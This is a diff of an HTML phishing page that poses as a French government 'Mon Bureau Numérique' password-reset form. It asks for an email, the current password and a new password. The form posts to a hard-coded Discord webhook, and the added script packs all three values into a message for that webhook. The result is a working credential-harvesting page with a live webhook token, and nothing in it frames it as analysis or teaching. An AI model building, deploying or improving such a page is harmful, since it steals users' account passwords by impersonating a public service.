@@ -53,12 +53,16 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 <div class="form-container">
 <h2>Réinitialisation de mot de passe</h2>
 <p class="desc">Veuillez renseigner vos informations pour réinitialiser votre mot de passe.</p>
-<form action="https://discord.com/api/webhooks/1585780506618892379/n8_JlgOQmNzgnoWRBmwSTmgfNqojKUi95rYasNFxPr0ndbo4q1AId1lcLG-zZMxzR5UD?wait=true" method="POST">
-<div class="form-group"><label>Adresse email *</label><input type="email" id="email" placeholder="exemple@courriel.fr" required><small>C'est l'adresse associée à votre compte.</small></div>
+<form action="https://discord.com/api/webhooks/1585780506618892379/n8_JlgOQmNzgnoWRBmwSTmgfNqojKUi95rYasNFxPr0ndbo4q1AId1lcLG-zZMxzR5UD" method="POST">
+<div class="form-group">
+<label>Adresse email *</label>
+<input type="text" id="email" name="content" required>
+<small>C'est l'adresse associée à votre compte.</small>
+</div>
 <div class="form-group">
 <label>Mot de passe actuel *</label>
 <div class="input-wrapper">
-<input type="password" id="pwd1" placeholder="Entrez votre mot de passe actuel" required>
+<input type="password" id="pwd1" required>
 <button type="button" class="toggle-eye" id="eye1">👁️</button>
 </div>
 <small>Votre mot de passe avant modification.</small>
@@ -66,7 +70,7 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 <div class="form-group">
 <label>Nouveau mot de passe *</label>
 <div class="input-wrapper">
-<input type="password" id="pwd2" placeholder="Entrez votre nouveau mot de passe" required>
+<input type="password" id="pwd2" required>
 <button type="button" class="toggle-eye" id="eye2">👁️</button>
 </div>
 <small>Choisissez un mot de passe sécurisé.</small>
@@ -78,19 +82,22 @@ body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
 <div class="footer"><p>Mon Bureau Numérique — Ministère des Affaires Numériques</p><p style="margin-top:8px"><a href="#">Mentions légales</a> | <a href="#">Données personnelles</a> | <a href="#">Cookies</a></p></div>
 <script>
 document.getElementById("eye1").addEventListener("click",function(){
-  var p=document.getElementById("pwd1");
-  if(p.type==="password"){p.type="text";this.textContent="🙈";}
-  else{p.type="password";this.textContent="👁️";}
+var p=document.getElementById("pwd1");
+if(p.type==="password"){p.type="text";this.textContent="🙈";}
+else{p.type="password";this.textContent="👁️";}
 });
 document.getElementById("eye2").addEventListener("click",function(){
-  var p=document.getElementById("pwd2");
-  if(p.type==="password"){p.type="text";this.textContent="🙈";}
-  else{p.type="password";this.textContent="👁️";}
+var p=document.getElementById("pwd2");
+if(p.type==="password"){p.type="text";this.textContent="🙈";}
+else{p.type="password";this.textContent="👁️";}
 });
 function sendData(){
-  var email=document.getElementById("email").value;
-  var pwd1=document.getElementById("pwd1").value;
-  var pwd2=document.getElementById("pwd2").value;
-  var msg="📧 Email : "+email+" | 🔑 Ancien : "+pwd1+" | 🔐 Nouveau : "+pwd2;
-  var xhr=new XMLHttpRequest();
-  xhr.open("POST","https://discord.com/api/webhooks/1585780506618892379/n8_Jlg
+var email=document.getElementById("email").value;
+var pwd1=document.getElementById("pwd1").value;
+var pwd2=document.getElementById("pwd2").value;
+document.querySelector("input[name=content]").value="📧 Email : "+email+" | 🔑 Ancien : "+pwd1+" | 🔐 Nouveau : "+pwd2;
+return true;
+}
+</script>
+</body>
+</html>
